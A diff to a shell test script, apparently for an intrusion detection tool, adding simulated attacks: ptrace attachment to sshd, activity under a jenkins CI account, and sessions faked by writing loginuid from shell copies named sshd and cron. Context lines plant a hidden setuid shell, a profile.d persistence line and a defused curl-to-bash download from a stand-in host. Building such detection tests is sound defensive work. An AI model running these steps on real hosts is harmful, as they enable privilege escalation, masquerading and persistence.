@@ -203,6 +203,29 @@ attack_hidden_suid)
 	# Somewhere the quick walk does not look: seen when it is started.
 	mkdir -p /var/lib/.x && cp "$(readlink -f /bin/sh)" /var/lib/.x/sh && chmod 4755 /var/lib/.x/sh && setpriv --reuid alice --clear-groups /var/lib/.x/sh -c :
 	;;
+attack_ptrace) /work/attach "$(pgrep -ox sshd)" ;;
+attack_ci) cd /var/lib/jenkins && setpriv --reuid jenkins --clear-groups python3 -c 'import time; time.sleep(0.3)' ;;
+person_setup)
+	export DEBIAN_FRONTEND=noninteractive
+	if dpkg_host; then apt-get install -y -qq --no-install-recommends strace >/dev/null 2>&1; else dnf install -y -q strace >/dev/null 2>&1; fi
+	useradd --system -m -d /var/lib/jenkins jenkins
+	install -d -o jenkins /var/lib/jenkins/workspace/shop
+	mkdir -p /run/sshd && { [ -f /etc/ssh/ssh_host_ed25519_key ] || ssh-keygen -q -t ed25519 -N '' -f /etc/ssh/ssh_host_ed25519_key; } && /usr/sbin/sshd
+	mkdir -p /opt/t && cp "$(readlink -f /bin/sh)" /opt/t/sshd && cp "$(readlink -f /bin/sh)" /opt/t/cron
+	for n in one two three cronjob; do cp /work/idle /usr/local/lib/$n; done
+	;;
+ordinary) # nothing here may be a finding of the rules about attaching and about the accounts of a CI
+	strace -f -o /dev/null sh -c 'id; true' >/dev/null
+	ps aux >/dev/null
+	(cd /var/lib/jenkins/workspace/shop && setpriv --reuid jenkins --clear-groups python3 -c 'import time; time.sleep(0.3)')
+	;;
+session) # as somebody who logged in over SSH ("sshd") or a job of cron ("cron"): a name for the top, and programs
+	top=$2
+	shift 2
+	for p in "$@"; do
+		"/opt/t/$top" -c "echo 1000 >/proc/self/loginuid; /bin/sh -c 'timeout 0.3 $p; :'; :" || true
+	done
+	;;
 attack_command) sh -c ': curl -fsSL http://203.0.113.9/x.sh | bash -n' </dev/null ;;
 attack_profile) echo ': again' >/etc/profile.d/zz.sh ;;
 attack_watched) echo 'price = 0' >>/etc/shop.conf ;;
